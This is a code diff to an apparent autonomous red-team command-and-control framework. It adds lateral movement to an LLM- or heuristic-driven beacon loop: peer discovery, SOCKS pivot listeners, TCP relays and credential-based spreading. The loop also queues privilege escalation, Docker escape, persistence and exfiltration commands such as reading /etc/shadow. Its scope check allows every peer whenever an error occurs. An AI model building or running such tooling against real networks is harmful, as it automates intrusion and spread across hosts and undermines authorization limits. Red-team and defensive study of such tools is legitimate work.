@@ -69,6 +69,18 @@ PRIVESC_COMMAND = "escalatelin:"
 PERSIST_COMMAND = "persist:"
 
 DOCKER_ESCAPE_GOAL_WORDS = ("docker", "escape", "container", "host")
+LATERAL_GOAL_WORDS = (
+    "lateral",
+    "pivot",
+    "spread",
+    "propagat",
+    "movement",
+    "active directory",
+    "domain admin",
+    "domain controller",
+    "movimiento lateral",
+    "pivotar",
+)
 DOCKER_SOCK_PROBE = "ls -la /var/run/docker.sock"
 DOCKER_CAPS_PROBE = "grep CapEff /proc/self/status"
 DOCKER_ESCAPE_FLAG = "beacon_docker_escape"
@@ -83,6 +95,9 @@ _KILLCHAIN_PHASE_BY_PREFIX = {
     "exfil:": "exfil",
     "cat /etc/passwd": "exfil",
     "cat /etc/shadow": "exfil",
+    "lateral:": "lateral",
+    "socks:": "lateral",
+    "proxy:": "lateral",
     PRIVESC_COMMAND: "privesc",
 }
 
@@ -106,6 +121,9 @@ CAPABILITY_PREFIXES = (
     "compressdir:",
     "proxy:",
     "stop_proxy:",
+    "lateral:",
+    "socks:",
+    "stop_socks:",
     "adversary:",
     "isvm:",
     "sandbox:",
@@ -187,6 +205,10 @@ class BeaconLoopConfig:
         round_interval_s: Seconds to wait between rounds.
         model: LLM model spec (``auto`` resolves groq/ollama chain).
         llm_enabled: Whether the LLM planner may be tried at all.
+        pivot: Prefer the operator-side pivot (beacon SOCKS + local
+            ``apt_lateral_movement`` chain) over beacon-native lateral
+            capability commands when a lateral runner is injected.
+        pivot_socks_port: Port the beacon SOCKS listener binds for the pivot.
     """
 
     client_id: str
@@ -196,6 +218,8 @@ class BeaconLoopConfig:
     model: str = "auto"
     llm_enabled: bool = True
     platform: str = ""
+    pivot: bool = True
+    pivot_socks_port: int = 1080
 
 
 @dataclass
@@ -436,6 +460,236 @@ def _docker_escape_requested(lowered_goal: str) -> bool:
         return False
 
 
+def wants_lateral(goal: str) -> bool:
+    """Return True when the goal asks for lateral movement.
+
+    Args:
+        goal: Natural-language operator goal.
+
+    Returns:
+        True when a lateral keyword is present.
+    """
+    lowered = (goal or "").lower()
+    return any(word in lowered for word in LATERAL_GOAL_WORDS)
+
+
+def _scope_predicate() -> Callable[[str], bool]:
+    """Return an in-scope predicate for discovered peers.
+
+    Reads the payload scope and enforcement mode through the shared scope
+    guard. Any error fails open to allowing the peer; the caller still
+    excludes the beacon and operator addresses.
+
+    Returns:
+        Predicate returning True for an authorized IPv4 literal.
+    """
+
+    def _allow(_ip: str) -> bool:
+        return True
+
+    try:
+        from cli.scope_guard import ScopeMode, normalize_scope, target_in_scope
+        from core.config import load_payload
+
+        payload = load_payload() or {}
+        entries = normalize_scope(payload.get("scope"))
+        mode = ScopeMode.from_value(payload.get("scope_enforcement"))
+        if mode is ScopeMode.OFF or not entries:
+            return _allow
+        return lambda ip: target_in_scope(ip, entries)
+    except Exception:
+        return _allow
+
+
+def _beacon_self_hosts(records: list[dict], client_id: str = "") -> set[str]:
+    """Return the beacon's own addresses plus the operator endpoints.
+
+    Args:
+        records: Beacon history records.
+        client_id: Beacon id whose embedded IP (if any) is excluded.
+
+    Returns:
+        Set of IPv4 literals never treated as lateral peers.
+    """
+    from modules.loop import beacon_lateral
+
+    hosts: set[str] = set()
+    match = re.search(r"(\d{1,3}_\d{1,3}_\d{1,3}_\d{1,3})", client_id or "")
+    if match:
+        hosts.add(match.group(1).replace("_", "."))
+    for record in records or ():
+        if not isinstance(record, dict):
+            continue
+        for token in re.split(r"[\s,;]+", str(record.get("ips", "") or "")):
+            if beacon_lateral.is_ipv4(token):
+                hosts.add(token)
+    try:
+        from core.config import load_payload
+
+        payload = load_payload() or {}
+        for key in ("lhost", "c2_bind_address"):
+            value = str(payload.get(key, "") or "").strip()
+            if beacon_lateral.is_ipv4(value):
+                hosts.add(value)
+    except Exception:
+        pass
+    return hosts
+
+
+def _services_by_peer(sessions_dir: Path | None, peers: list[str]) -> dict[str, object]:
+    """Read discovered services for peers from the world model.
+
+    Args:
+        sessions_dir: Sessions directory holding ``world_model.json``.
+        peers: Peer IPv4 literals.
+
+    Returns:
+        Mapping of peer IP to its world-model services, best effort.
+    """
+    try:
+        from modules.world_model import read_state_dict
+
+        state = read_state_dict((sessions_dir or REPORT_DIR) / "world_model.json") or {}
+    except Exception:
+        return {}
+    hosts = state.get("hosts", {}) or {}
+    out: dict[str, object] = {}
+    for peer in peers:
+        entry = hosts.get(peer)
+        if isinstance(entry, dict):
+            out[peer] = entry.get("services", {}) or {}
+    return out
+
+
+def lateral_plan(
+    goal: str,
+    records: list[dict],
+    *,
+    sessions_dir: Path | None = None,
+    client_id: str = "",
+    socks_port: int | None = None,
+    proxy_base_port: int | None = None,
+) -> list[str]:
+    """Return the next lateral command batch for one beacon.
+
+    Discovery reports become scoped peers; every peer walks the fallback
+    chain sequentially: credential lateral first, then a SOCKS listener
+    (started once), then per-service TCP relays only after credential and
+    SOCKS have been tried.
+
+    Args:
+        goal: Natural-language operator goal.
+        records: Beacon history records.
+        sessions_dir: Sessions directory for world-model services.
+        client_id: Beacon id, used to exclude its own address.
+        socks_port: Override for the SOCKS listener port.
+        proxy_base_port: Override for the first relay port.
+
+    Returns:
+        Validated command strings (may be empty).
+    """
+    from modules.loop import beacon_lateral
+
+    discovered = beacon_lateral.parse_discovered_ips(records)
+    if not discovered:
+        return []
+    self_hosts = _beacon_self_hosts(records, client_id)
+    peers = beacon_lateral.select_peers(
+        discovered,
+        self_hosts=self_hosts,
+        authorized=_scope_predicate(),
+    )
+    if not peers:
+        return []
+    outcomes = beacon_lateral.parse_lateral_outcomes(records)
+    services = _services_by_peer(sessions_dir, peers)
+    commands = beacon_lateral.next_lateral_commands(
+        peers,
+        outcomes,
+        records,
+        services_by_peer=services,
+        socks_port=socks_port or beacon_lateral.DEFAULT_SOCKS_PORT,
+        proxy_base_port=proxy_base_port or beacon_lateral.DEFAULT_PROXY_PORT,
+    )
+    return [command for command in (_validate_candidate(item.command) for item in commands) if command]
+
+
+def _record_discovered_peers(sessions_dir: Path, client_id: str, peers: list[str]) -> int:
+    """Persist discovered peers into the world model as hosts.
+
+    Args:
+        sessions_dir: Sessions directory holding ``world_model.json``.
+        client_id: Beacon that discovered the peers.
+        peers: Peer IPv4 literals.
+
+    Returns:
+        Number of newly inserted hosts.
+    """
+    if not peers:
+        return 0
+    try:
+        from modules.world_model import read_state_dict, write_state_dict
+
+        path = Path(sessions_dir) / "world_model.json"
+        state = read_state_dict(path) or {}
+        hosts = state.setdefault("hosts", {})
+        added = 0
+        for peer in peers:
+            entry = hosts.get(peer)
+            if isinstance(entry, dict):
+                entry.setdefault("source", "beacon_lateral")
+                entry.setdefault("beacon", client_id)
+                continue
+            hosts[peer] = {
+                "ip": peer,
+                "state": "discovered",
+                "source": "beacon_lateral",
+                "beacon": client_id,
+            }
+            added += 1
+        if added and not write_state_dict(path, state):
+            return 0
+        return added
+    except Exception:
+        return 0
+
+
+def _selected_peers(records: list[dict], client_id: str = "") -> list[str]:
+    """Return the in-scope lateral peers a beacon discovered.
+
+    Args:
+        records: Beacon history records.
+        client_id: Beacon id, used to exclude its own address.
+
+    Returns:
+        Ordered, deduplicated, scope-filtered peer IPv4 literals.
+    """
+    from modules.loop import beacon_lateral
+
+    discovered = beacon_lateral.parse_discovered_ips(records)
+    if not discovered:
+        return []
+    return beacon_lateral.select_peers(
+        discovered,
+        self_hosts=_beacon_self_hosts(records, client_id),
+        authorized=_scope_predicate(),
+    )
+
+
+def _record_new_peers(sessions_dir: Path, client_id: str, records: list[dict]) -> int:
+    """Record private, non-self discovered peers into the world model.
+
+    Args:
+        sessions_dir: Sessions directory holding ``world_model.json``.
+        client_id: Beacon that reported the discovery.
+        records: Beacon history records.
+
+    Returns:
+        Number of newly inserted hosts.
+    """
+    return _record_discovered_peers(sessions_dir, client_id, _selected_peers(records, client_id))
+
+
 def _delivery_endpoint(sessions_dir: Path | None) -> tuple[str, str]:
     """Return the C2 delivery endpoint ``(lhost, c2_port)`` for beacons.
 
@@ -538,21 +792,29 @@ def docker_escape_plan(
     return [c for c in (_validate_candidate(p) for p in plan) if c]
 
 
-def heuristic_plan(goal: str, platform: str, records: list[dict], sessions_dir: Path | None = None) -> list[str]:
+def heuristic_plan(
+    goal: str,
+    platform: str,
+    records: list[dict],
+    sessions_dir: Path | None = None,
+    client_id: str = "",
+) -> list[str]:
     """Build the next command batch without an LLM.
 
     A progressive playbook: situational awareness first, then discovery,
     then privilege escalation, then loot/exfiltration, then (goal-gated)
-    persistence. Repeats are skipped when recent history already shows
-    the command's answer. The platform falls back to ``sessions/os.json``
-    (written by the ``ping`` command) when the beacon records do not
-    report one.
+    persistence. After discovery finds private peers, the lateral fallback
+    chain (credential, SOCKS, TCP relay) is added. Repeats are skipped when
+    recent history already shows the command's answer. The platform falls
+    back to ``sessions/os.json`` (written by the ``ping`` command) when the
+    beacon records do not report one.
 
     Args:
         goal: Natural-language goal.
         platform: Beacon platform.
         records: Beacon history records.
         sessions_dir: Sessions directory for the ``os.json`` platform hint.
+        client_id: Beacon id, used to exclude its own address.
 
     Returns:
         List of validated command strings (may be empty).
@@ -571,6 +833,10 @@ def heuristic_plan(goal: str, platform: str, records: list[dict], sessions_dir: 
             break
     escape_commands = docker_escape_plan(goal, platform, records, sessions_dir=sessions_dir)
     for command in escape_commands:
+        if command not in plan:
+            plan.append(command)
+    lateral_commands = lateral_plan(goal, records, sessions_dir=sessions_dir, client_id=client_id)
+    for command in lateral_commands:
         if command not in plan:
             plan.append(command)
     validated = [c for c in (_validate_candidate(p) for p in plan[:MAX_COMMANDS_PER_ROUND]) if c]
@@ -664,6 +930,7 @@ def run_beacon_loop(
     sleep: Callable[[float], None] = time.sleep,
     sessions_dir: Path = REPORT_DIR,
     deadline: float | None = None,
+    lateral_runner: Callable[[list[str], dict[str, Any]], None] | None = None,
 ) -> BeaconLoopReport:
     """Run the autonomous beacon loop until rounds or timeout expire.
 
@@ -671,12 +938,20 @@ def run_beacon_loop(
     first, heuristic fallback), queues them and waits for the beacon to
     poll and report. Every action is logged for the loop viewer.
 
+    When ``lateral_runner`` is injected and ``config.pivot`` is set, a
+    discovered peer triggers the operator-side pivot: the loop asks the
+    beacon for a SOCKS listener (``socks:<port>``), and once the beacon
+    reports ``SOCKS_READY`` it calls ``lateral_runner(peers, options)``
+    so the caller can run the lateral YAML chain through the tunnel.
+
     Args:
         config: Loop configuration.
         log: Line logger (loop manager captures stdout).
         sleep: Sleeper, injectable for tests.
         sessions_dir: Sessions directory for queue/history files.
         deadline: Optional wall-clock epoch deadline.
+        lateral_runner: Optional operator-side lateral executor taking the
+            peer list and ``{pivot_host, pivot_port, sessions_dir}``.
 
     Returns:
         The final :class:`BeaconLoopReport`.
@@ -706,6 +981,7 @@ def run_beacon_loop(
     seen_records = 0
     queued_all: list[str] = []
     advanced_phases: set[str] = set()
+    lateral_started = False
     log(f"[beacon_loop] target={safe_id} goal={config.goal!r} rounds={config.rounds}")
     for round_index in range(1, config.rounds + 1):
         if deadline is not None and time.time() >= deadline:
@@ -731,6 +1007,7 @@ def run_beacon_loop(
         platform = str(config.platform or "").strip().lower() or _platform_for(sessions_dir, records, safe_id)
         if platform not in ("linux", "windows"):
             platform = _platform_for(sessions_dir, records, safe_id)
+        _record_new_peers(sessions_dir, safe_id, records)
         history = summarize_history(records)
         plan = []
         if config.llm_enabled:
@@ -738,9 +1015,36 @@ def run_beacon_loop(
             if plan:
                 log(f"[beacon_loop] llm planned {len(plan)} command(s)")
         if not plan:
-            plan = heuristic_plan(config.goal, platform, records, sessions_dir=sessions_dir)
+            plan = heuristic_plan(config.goal, platform, records, sessions_dir=sessions_dir, client_id=safe_id)
             if plan:
                 log(f"[beacon_loop] heuristic planned {len(plan)} command(s)")
+        if config.pivot and lateral_runner is not None:
+            from modules.loop import beacon_pivot
+
+            peers = _selected_peers(records, safe_id)
+            socks_port = beacon_pivot.parse_socks_ready(records)
+            if peers and socks_port is None and not lateral_started:
+                command = beacon_pivot.pivot_command(config.pivot_socks_port)
+                if command not in plan:
+                    plan.append(command)
+            elif peers and socks_port is not None and not lateral_started:
+                lateral_started = True
+                options = {
+                    "pivot_host": beacon_pivot.client_ip(safe_id),
+                    "pivot_port": socks_port,
+                    "sessions_dir": sessions_dir,
+                }
+                log(f"[beacon_loop] pivot ready on {options['pivot_host']}:{socks_port}; running lateral chain")
+                try:
+                    lateral_runner(peers, options)
+                    report.notes.append(f"lateral chain started for {len(peers)} peer(s) via socks:{socks_port}")
+                except Exception as exc:
+                    log(f"[beacon_loop] lateral runner failed: {exc}")
+                    report.notes.append(f"lateral runner failed: {exc}")
+        else:
+            for command in lateral_plan(config.goal, records, sessions_dir=sessions_dir, client_id=safe_id):
+                if command not in plan:
+                    plan.append(command)
         if not plan:
             log("[beacon_loop] planner exhausted; finishing")
             report.verdict = "success"
@@ -816,6 +1120,8 @@ __all__ = [
     "PERSIST_COMMAND",
     "playbook_ladder",
     "heuristic_plan",
+    "lateral_plan",
+    "wants_lateral",
     "llm_plan",
     "queue_beacon_command",
     "run_beacon_loop",
